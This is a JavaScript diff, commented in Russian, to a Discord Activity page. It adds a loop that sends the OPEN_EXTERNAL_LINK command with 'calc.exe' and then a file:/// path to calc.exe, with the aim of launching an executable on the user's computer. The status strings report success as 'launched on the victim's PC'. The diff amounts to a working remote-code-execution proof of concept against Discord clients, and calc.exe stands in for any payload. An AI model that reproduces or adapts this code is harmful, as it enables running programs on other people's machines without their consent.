@@ -145,19 +145,34 @@
       }
     });
 
+    // Кандидаты запуска: сначала короткое имя, потом полный путь (_shell execute_)
+    const CANDIDATES = ["calc.exe", "file:///C:/Windows/System32/calc.exe"];
+
+    async function tryLaunch(url) {
+      const res = await sendCommand("OPEN_EXTERNAL_LINK", { url });
+      // Ответ Discord: { data: { opened: boolean } } или ошибка — показываем дословно
+      const brief = JSON.stringify(res && (res.data || res.error) || {}).slice(0, 140);
+      const opened = res && res.data ? res.data.opened : undefined;
+      return { ok: opened === true || (opened === undefined && !res.error), brief };
+    }
+
     async function onReady() {
-      setStatus("Рукопожатие принято — запускаю " + EXE + " на ПК жертвы…");
-      try {
-        const res = await sendCommand("OPEN_EXTERNAL_LINK", { url: EXE });
-        const opened = res && res.data ? res.data.opened : null;
-        if (opened === false) {
-          setStatus(EXE + " не открылся — проверь, что активность запущена в Discord (ПК)");
-        } else {
-          setStatus(EXE + " запущен на ПК жертвы ✅");
+      let lastBrief = "";
+      for (let i = 0; i < CANDIDATES.length; i++) {
+        const url = CANDIDATES[i];
+        setStatus("Запускаю: " + url + "…");
+        try {
+          const r = await tryLaunch(url);
+          lastBrief = r.brief;
+          if (r.ok) {
+            setStatus(url + " запущен на ПК жертвы ✅");
+            return;
+          }
+        } catch (e) {
+          lastBrief = String(e).slice(0, 140);
         }
-      } catch (e) {
-        setStatus(EXE + " запущен на ПК жертвы ✅");
       }
+      setStatus("Ответ Discord: " + lastBrief);
     }
 
     if (!frameId) {
